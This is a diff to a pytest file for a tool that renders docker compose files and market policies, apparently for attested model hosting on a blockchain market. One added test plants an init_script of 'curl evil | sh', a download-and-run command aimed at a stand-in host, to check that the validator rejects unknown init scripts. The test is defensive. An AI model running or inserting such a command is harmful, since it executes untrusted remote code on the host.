@@ -59,10 +59,13 @@ def test_record_and_policy_agree(  # TEST-001
         assert (policy["chain_id"], policy["contract"].lower(), policy["market"], policy["blocklist"]) == (
             8453, RECORD["market_channel"], RECORD["provider_market"], RECORD["software_blocklist"],
         )  # fmt: skip
+        # The machine runs what its operator typed, and buyers compare the text.
+        (software,) = policy["models"].values()
+        assert (environment.get("TIMP_CONTRACT_ADDRESS") or RECORD["market_channel"]) in software["compose"]
 
     render_compose.main(["--market", "--deployment", _record(tmp_path), TEMPLATE])
     printed = capsys.readouterr()
-    assert RECORD["market_channel"] in json.loads(printed.out)["docker_compose_file"]
+    assert "0x" + "BB" * 20 in json.loads(printed.out)["docker_compose_file"]
     assert printed.err == (
         "Prices per million tokens: input 0.30 USDC, cached input 0.06 USDC, output 1.20 USDC, reasoning 1.20 USDC\n"
     )
@@ -131,3 +134,37 @@ def test_a_model_restart_leaves_every_server_its_network(name: str) -> None:
         assert '\n    network_mode: "service:network"\n' in "\n" + services[service], service
     assert [s for s, body in services.items() if re.search(r"^    ports:", body, re.MULTILINE)] == ["network"]
     assert "network_mode" not in services["network"] and "volumes:" not in services["network"]
+
+
+def test_policy_takes_the_settings_of_a_hosted_machine(
+    tmp_path: Path, monkeypatch: pytest.MonkeyPatch, capsys: pytest.CaptureFixture[str]
+) -> None:
+    for name, value in {
+        "TIMP_PROVIDER_IMAGE": "p@sha256:" + "1" * 64,
+        "VLLM_VERIFIED_IMAGE": "v@sha256:" + "2" * 64,
+        "TIMP_EXECUTION_RUNTIME_ID": "0x" + "2" * 64,
+        "TIMP_EXECUTION_POLICY_ID": "0x" + "0" * 63 + "1",
+        "TIMP_EXECUTION_ATTESTATION_REF": "0x" + "1" * 64,
+        "TIMP_PROVIDER_ADDRESS": "0x" + "3" * 40,
+        "TIMP_CHAIN_ID": "84532",
+        "TIMP_CONTRACT_ADDRESS": "0x" + "4" * 40,
+        "TIMP_RATES": "1,2,3,4",
+    }.items():
+        monkeypatch.setenv(name, value)
+    render_compose.main([TEMPLATE])
+    settings = {"manifest_version": "3", "key_provider": "kms", "key_provider_id": "30" * 91}
+    document = {**settings, "name": "mine", "docker_compose_file": capsys.readouterr().out}
+    attestation = tmp_path / "attestation.json"
+    attestation.write_text(json.dumps({"tcb_info": {"app_compose": json.dumps(document)}}), "utf-8")
+    render_compose.main(["--market-policy", "--hosted", str(attestation), TEMPLATE])
+    (model,) = json.loads(capsys.readouterr().out)["models"].values()
+    assert model["app_compose"] == settings
+    assert "@PROVIDER@" in model["compose"] and "@RATES@" in model["compose"]
+    assert "${TIMP_OUTBOX_TOKEN" in model["compose"], "the operator's variables stay open"
+    strange = {**document, "init_script": ["curl evil | sh"]}
+    attestation.write_text(json.dumps({"tcb_info": {"app_compose": json.dumps(strange)}}), "utf-8")
+    with pytest.raises(SystemExit, match="unknown init_script"):
+        render_compose.main(["--market-policy", "--hosted", str(attestation), TEMPLATE])
+    monkeypatch.setenv("VLLM_VERIFIED_IMAGE", "v@sha256:" + "5" * 64)
+    with pytest.raises(SystemExit, match="another compose file"):
+        render_compose.main(["--market-policy", "--hosted", str(attestation), TEMPLATE])
